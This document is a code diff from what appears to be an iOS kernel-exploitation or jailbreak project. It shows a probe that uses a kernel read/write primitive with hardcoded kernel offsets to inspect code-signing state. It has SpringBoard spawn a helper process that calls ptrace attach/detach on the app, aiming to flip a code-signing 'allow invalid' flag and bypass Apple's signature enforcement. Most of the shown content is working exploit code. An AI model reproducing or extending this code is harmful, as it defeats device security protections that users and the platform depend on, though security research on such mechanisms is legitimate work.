@@ -530,38 +530,41 @@ static void P1rPostExecAll(uint64_t mapAddr) {
 }
 
 
-#include <fcntl.h>
-#include <spawn.h>
-extern char **environ;
+extern BOOL krw_duo_springboard_ptrace_helper(int targetPid, const char* exePath, const char* outPath, krw_log_block_t logger, NSError** error);
 
 __attribute__((constructor))
-static void P1z4HelperCtor(void) {
+static void P1z5HelperCtor(void) {
     @autoreleasepool {
         NSArray* args = [[NSProcessInfo processInfo] arguments];
-        NSUInteger idx = [args indexOfObject:@"--p1z4-helper"];
-        if (idx == NSNotFound || idx + 1 >= args.count) return;
-        int fd = [[args objectAtIndex:(idx + 1)] intValue];
-        errno = 0;
-        int r = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
-        int e = errno;
-        if (fd > 2) {
-            int out[2] = {r, e};
-            ssize_t w = write(fd, out, sizeof(out)); (void)w;
-            close(fd);
+        NSUInteger idx = [args indexOfObject:@"--p1z4-helper2"];
+        if (idx == NSNotFound || idx + 2 >= args.count) return;
+        pid_t targetPid = [[args objectAtIndex:(idx + 1)] intValue];
+        NSString* outPath = [args objectAtIndex:(idx + 2)];
+        int fd = open([outPath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        char line[256];
+        int len = 0;
+        if (targetPid > 1) {
+            errno = 0; int r1 = ptrace(14 /* PT_ATTACHEXC */, targetPid, NULL, 0); int e1 = errno;
+            usleep(80000);
+            errno = 0; int r2 = ptrace(11 /* PT_DETACH */, targetPid, NULL, 0); int e2 = errno;
+            len = snprintf(line, sizeof(line), "helper attach r1=%d e1=%d detach r2=%d e2=%d\n", r1, e1, r2, e2);
+        } else {
+            len = snprintf(line, sizeof(line), "bad targetPid=%d\n", targetPid);
         }
-        // Stay alive briefly so parent can observe and reap us cleanly without SIGSTOP hangs.
-        usleep(400000);
+        if (fd >= 0) {
+            write(fd, line, len); fsync(fd); close(fd);
+        }
+        usleep(50000);
         _exit(0);
     }
 }
 
-static void P1z4LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t map, uint64_t selfProc, uint64_t gateByteAddr) {
+static void P1z5LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t map, uint64_t selfProc) {
     uint8_t ab = 0xee; TXMP1Read(txmAS + 0x30, &ab, 1);
     uint32_t csf = 0; TXMP1Read(procRO + 0x24, &csf, 4);
     uint64_t mf = TXMP1Read64(map + 0xf8);
     uint32_t lflag = 0; TXMP1Read(selfProc + 0x448, &lflag, 4);
-    uint8_t gb = 0; TXMP1Read(gateByteAddr, &gb, 1);
-    TXMP1_LOG(@"STATE [%s] allowByte=%u csflags=%#x map_f8=%#llx p_lflag=%#x txmGateByte=%#x", tag, ab, csf, (unsigned long long)mf, lflag, gb);
+    TXMP1_LOG(@"STATE [%s] allowByte=%u csflags=%#x map_f8=%#llx p_lflag=%#x", tag, ab, csf, (unsigned long long)mf, lflag);
 }
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
@@ -570,11 +573,12 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z4.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z5.log"];
+      NSString* helperOutPath = [docsDir stringByAppendingPathComponent:@"p1z5_helper_result.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z4 (posix_spawn own binary helper PT_TRACE_ME -> cs_allow_invalid(parent Terminus))");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z5 (SpringBoard RemoteCall posix_spawn helper -> PT_ATTACHEXC/PT_DETACH -> cs_allow_invalid)");
       int st = -1;
-      for (int attempt = 0; attempt < 8; attempt++) {
+      for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
           if (st == KRWStatusOK) break;
           TXMP1_LOG(@"krw_init attempt %d failed cleanly: %@ - deinit & retry after 3s", attempt, krw_last_error());
@@ -593,7 +597,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       gKmapMin = 0xffffff8000000000ULL;
       gKmapMax = 0xffffffff00000000ULL;
 
-      if (!RCDemoResolveTarget(nil)) {
+      NSString* layErr = nil;
+      if (!RCDemoResolveTarget(&layErr)) {
+          TXMP1_LOG(@"layout resolve failed: %@ - clean deinit", layErr);
           int dsl = krw_deinit();
           TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d layout_fail", dsl);
           finish(NO);
@@ -606,73 +612,32 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       uint64_t pmap = RCDemoPointerForAccess(TXMP1Read64(map + 0x58));
       uint64_t txmAS = RCDemoPointerForAccess(TXMP1Read64(pmap + 0x88));
       uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
-      uint64_t gateByteAddr = 0xfffffff007c08ed0ULL;
-      uint64_t slide = info.kernelSlide;
-      TXMP1_LOG(@"selfProc=%#llx map=%#llx pmap=%#llx txmAS=%#llx pid=%d", (unsigned long long)selfProc, (unsigned long long)map, (unsigned long long)pmap, (unsigned long long)txmAS, getpid());
-      P1z4LogState("baseline", txmAS, procRO, map, selfProc, gateByteAddr);
+      TXMP1_LOG(@"selfProc=%#llx txmAS=%#llx pid=%d", (unsigned long long)selfProc, (unsigned long long)txmAS, getpid());
+      P1z5LogState("baseline", txmAS, procRO, map, selfProc);
 
-      // Dump AMFI proc_check_debug hook (ops + 0x4e8) for offline disasm if needed
-      uint64_t macCntAddr = 0xfffffff007c5f274ULL;
-      uint32_t macCnt = 0; TXMP1Read(macCntAddr, &macCnt, 4);
-      uint64_t macArr = TXMP1Read64(macCntAddr + 0xc);
-      if (macCnt > 0 && macCnt <= 16 && macArr >= gKmapMin) {
-          for (uint32_t i = 0; i < macCnt; i++) {
-              uint64_t mp = TXMP1Read64(macArr + i * 8);
-              if (!mp || mp < gKmapMin) continue;
-              char pname[16]; memset(pname, 0, sizeof(pname));
-              TXMP1Read(mp, pname, 16);
-              uint64_t ops = TXMP1Read64(mp + 0x20);
-              if (ops >= gKmapMin) {
-                  uint64_t hRun = TXMP1Read64(ops + 0x998);
-                  uint64_t hDbg = TXMP1Read64(ops + 0x4e8);
-                  uint64_t hDbgVA = 0xfffffff000000000ULL | (hDbg & 0xffffffffULL);
-                  uint64_t hDbgStatic = hDbgVA - slide;
-                  TXMP1_LOG(@"MACPOL %s ops=%#llx runInvRaw=%#llx dbgHookRaw=%#llx dbgStatic=%#llx", pname, (unsigned long long)ops, (unsigned long long)hRun, (unsigned long long)hDbg, (unsigned long long)hDbgStatic);
-              }
-          }
-      }
-
-      // posix_spawn own signed executable as helper
       NSString* exePath = NSBundle.mainBundle.executablePath;
-      const char* exeC = [exePath UTF8String];
-      int pfd[2] = {-1, -1};
-      int pipeRc = pipe(pfd);
-      TXMP1_LOG(@"exePath=%@ pipeRc=%d fds=%d,%d", exePath, pipeRc, pfd[0], pfd[1]);
-      if (pipeRc == 0) {
-          fcntl(pfd[1], F_SETFD, 0); // ensure write fd survives spawn
-          char fdStr[32]; snprintf(fdStr, sizeof(fdStr), "%d", pfd[1]);
-          char* cargv[4];
-          cargv[0] = (char*)exeC;
-          cargv[1] = "--p1z4-helper";
-          cargv[2] = fdStr;
-          cargv[3] = NULL;
-          posix_spawnattr_t attr; posix_spawnattr_init(&attr);
-          pid_t cpid = -1;
-          int sperr = posix_spawn(&cpid, exeC, NULL, &attr, cargv, environ);
-          posix_spawnattr_destroy(&attr);
-          close(pfd[1]); pfd[1] = -1;
-          TXMP1_LOG(@"posix_spawn rc=%d (errno=%d) cpid=%d", sperr, errno, cpid);
-          if (sperr == 0 && cpid > 1) {
-              fcntl(pfd[0], F_SETFL, O_NONBLOCK);
-              int cb[2] = {-777, -777}; int got = 0;
-              for (int t = 0; t < 100 && got < (int)sizeof(cb); t++) {
-                  ssize_t n = read(pfd[0], ((uint8_t*)cb) + got, sizeof(cb) - got);
-                  if (n > 0) got += (int)n;
-                  else usleep(20000);
-              }
-              close(pfd[0]); pfd[0] = -1;
-              TXMP1_LOG(@"helper read got=%d childPTTraceMe ret=%d errno=%d", got, cb[0], cb[1]);
-              P1z4LogState("after_helper_pt_trace_me", txmAS, procRO, map, selfProc, gateByteAddr);
-              usleep(600000);
-              P1z4LogState("after_helper_exit_window", txmAS, procRO, map, selfProc, gateByteAddr);
-              int stc = 0; pid_t wp = -1;
-              for (int w = 0; w < 40; w++) { wp = waitpid(cpid, &stc, WNOHANG); if (wp == cpid) break; usleep(50000); }
-              TXMP1_LOG(@"reap child wp=%d status=%#x", wp, stc);
-          } else {
-              if (pfd[0] >= 0) close(pfd[0]);
-          }
+      NSError* rcErr = nil;
+      BOOL rcOk = krw_duo_springboard_ptrace_helper(getpid(), [exePath UTF8String], [helperOutPath UTF8String], ^(NSString* line) { TXMP1_LOG(@"RC: %@", line); }, &rcErr);
+      TXMP1_LOG(@"SpringBoard helper RC returned ok=%d err=%@ quarantined=%d", rcOk, rcErr.localizedDescription, krw_duo_worker_io_quarantined());
+
+      // Read helper result file (written by child attach/detach)
+      for (int r = 0; r < 20; r++) {
+          NSString* txt = [NSString stringWithContentsOfFile:helperOutPath encoding:NSUTF8StringEncoding error:nil];
+          if (txt.length) { TXMP1_LOG(@"HELPER RESULT FILE: %@", txt); break; }
+          usleep(200000);
       }
 
+      for (int i = 0; i < 40; i++) {
+          uint8_t ab = 0; TXMP1Read(txmAS + 0x30, &ab, 1);
+          if (ab & 1) { P1z5LogState("hit_allow", txmAS, procRO, map, selfProc); break; }
+          usleep(100000);
+      }
+      P1z5LogState("final", txmAS, procRO, map, selfProc);
+
+      if (krw_duo_worker_io_quarantined()) {
+          TXMP1_LOG(@"RemoteCall quarantined; parking forever without deinit/exit to protect kernel state");
+          for (;;) sleep(3600);
+      }
       uint8_t abEnd = 0; TXMP1Read(txmAS + 0x30, &abEnd, 1);
       int ds = krw_deinit();
       TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d allowByte=%u PASS", ds, abEnd);
